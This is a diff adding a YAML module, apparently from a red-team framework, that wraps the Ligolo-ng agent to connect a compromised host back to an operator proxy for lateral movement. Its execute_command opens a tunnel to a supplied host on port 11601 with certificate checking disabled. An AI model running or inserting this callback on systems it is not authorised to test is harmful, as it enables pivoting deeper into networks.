@@ -1,0 +1,28 @@
+name: ligolo_agent_headless
+description: |
+  Headless Ligolo-ng agent, the non-interactive agent surface of the
+  `ligolo` command. Connects the agent back to the operator proxy.
+
+  Operator flow:
+    assign lhost 10.0.0.1
+    ligolo_agent_headless
+  or inline:
+    ligolo_agent_headless --lhost 10.0.0.1
+
+  Requirements: ligolo-agent in PATH.
+author: LazyOwn RedTeam
+version: '1.0'
+enabled: true
+update: false
+os: any
+trigger: []
+params:
+- name: lhost
+  type: string
+  required: true
+  description: Operator host running the Ligolo proxy.
+tool:
+  name: ligolo-agent
+  execute_command: ligolo-agent -connect {lhost}:11601 -ignore-cert
+category: 05. Lateral Movement
+module_type: auxiliary
